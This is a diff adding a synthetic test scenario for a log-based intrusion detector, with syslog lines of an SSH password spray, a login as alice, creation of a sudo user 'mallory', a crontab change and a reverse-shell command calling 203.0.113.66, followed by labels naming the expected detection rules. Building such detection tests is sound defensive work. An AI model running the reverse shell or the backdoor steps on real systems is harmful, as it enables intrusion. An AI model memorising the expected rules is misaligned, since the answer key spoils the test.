@@ -1,0 +1,168 @@
+{
+ "schema_version": 1,
+ "id": "atk-028-full-account-takeover",
+ "title": "Full account takeover chain",
+ "description": "Spray, login as alice, new sudoer, crontab and a reverse shell within an hour.",
+ "tags": [
+  "chain",
+  "takeover"
+ ],
+ "source": "synthetic",
+ "start": "2026-11-02T10:00:00+00:00",
+ "servers": [
+  "web-1"
+ ],
+ "tenant_config": {},
+ "events": [
+  {
+   "server": "web-1",
+   "offset_s": 0.0,
+   "line": "<38>1 2026-11-02T10:00:00.000000+00:00 srv-web-1 sshd 4606 - -  Invalid user admin from 203.0.113.66 port 55084"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 0.391,
+   "line": "<38>1 2026-11-02T10:00:00.391000+00:00 srv-web-1 sshd 4606 - -  Failed password for invalid user admin from 203.0.113.66 port 59451 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 5.432,
+   "line": "<38>1 2026-11-02T10:00:05.432000+00:00 srv-web-1 sshd 29874 - -  Invalid user test from 203.0.113.66 port 57658"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 5.498,
+   "line": "<38>1 2026-11-02T10:00:05.498000+00:00 srv-web-1 sshd 29874 - -  Failed password for invalid user test from 203.0.113.66 port 56743 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 10.538,
+   "line": "<38>1 2026-11-02T10:00:10.538000+00:00 srv-web-1 sshd 57560 - -  Invalid user oracle from 203.0.113.66 port 45099"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 10.647,
+   "line": "<38>1 2026-11-02T10:00:10.647000+00:00 srv-web-1 sshd 57560 - -  Failed password for invalid user oracle from 203.0.113.66 port 53745 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 15.88,
+   "line": "<38>1 2026-11-02T10:00:15.880000+00:00 srv-web-1 sshd 37705 - -  Invalid user pi from 203.0.113.66 port 40869"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 15.908,
+   "line": "<38>1 2026-11-02T10:00:15.908000+00:00 srv-web-1 sshd 37705 - -  Failed password for invalid user pi from 203.0.113.66 port 38811 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 21.082,
+   "line": "<38>1 2026-11-02T10:00:21.082000+00:00 srv-web-1 sshd 35281 - -  Invalid user ubuntu from 203.0.113.66 port 53115"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 21.369,
+   "line": "<38>1 2026-11-02T10:00:21.369000+00:00 srv-web-1 sshd 35281 - -  Failed password for invalid user ubuntu from 203.0.113.66 port 46783 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 26.631,
+   "line": "<85>1 2026-11-02T10:00:26.631000+00:00 srv-web-1 sshd 53014 - -  pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.66  user=alice"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 26.707,
+   "line": "<38>1 2026-11-02T10:00:26.707000+00:00 srv-web-1 sshd 53014 - -  Failed password for alice from 203.0.113.66 port 60381 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 31.951,
+   "line": "<85>1 2026-11-02T10:00:31.951000+00:00 srv-web-1 sshd 16309 - -  pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.66  user=alice"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 32.033,
+   "line": "<38>1 2026-11-02T10:00:32.033000+00:00 srv-web-1 sshd 16309 - -  Failed password for alice from 203.0.113.66 port 51403 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 37.226,
+   "line": "<38>1 2026-11-02T10:00:37.226000+00:00 srv-web-1 sshd 6164 - -  Accepted password for alice from 203.0.113.66 port 38897 ssh2"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 37.456,
+   "line": "<86>1 2026-11-02T10:00:37.456000+00:00 srv-web-1 sshd 6164 - -  pam_unix(sshd:session): session opened for user alice(uid=1000) by (uid=0)"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 277.576,
+   "line": "<85>1 2026-11-02T10:04:37.576000+00:00 srv-web-1 sudo - - -    alice : PWD=/home/alice ; USER=root ; COMMAND=/usr/sbin/useradd -m mallory"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 277.666,
+   "line": "<86>1 2026-11-02T10:04:37.666000+00:00 srv-web-1 sudo - - - pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1000)"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 277.888,
+   "line": "<86>1 2026-11-02T10:04:37.888000+00:00 srv-web-1 useradd 62478 - -  new group: name=mallory, GID=1003"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 277.922,
+   "line": "<86>1 2026-11-02T10:04:37.922000+00:00 srv-web-1 useradd 62478 - -  new user: name=mallory, UID=1003, GID=1003, home=/home/mallory, shell=/bin/bash, from=/dev/pts/0"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 338.236,
+   "line": "<86>1 2026-11-02T10:05:38.236000+00:00 srv-web-1 gpasswd 12585 - -  user mallory added by root to group sudo"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 698.553,
+   "line": "<78>1 2026-11-02T10:11:38.553000+00:00 srv-web-1 crontab 17802 - -  (alice) REPLACE (alice)"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 878.822,
+   "line": "<85>1 2026-11-02T10:14:38.822000+00:00 srv-web-1 sudo - - -    alice : PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/bash -c bash -i >& /dev/tcp/203.0.113.66/4443 0>&1"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 878.919,
+   "line": "<86>1 2026-11-02T10:14:38.919000+00:00 srv-web-1 sudo - - - pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1000)"
+  }
+ ],
+ "labels": {
+  "verdict": "malicious",
+  "expected_rules": [
+   "R01",
+   "R02",
+   "R05",
+   "R06",
+   "R09",
+   "R12"
+  ],
+  "incidents": [
+   {
+    "rules": [
+     "R01",
+     "R02",
+     "R05",
+     "R06",
+     "R09",
+     "R12"
+    ],
+    "severity": "critical",
+    "playbook": "account_takeover"
+   }
+  ],
+  "severity": "critical",
+  "playbook": "account_takeover",
+  "notes": "",
+  "labeled_by": "generator",
+  "labeled_at": "2026-11-29"
+ }
+}
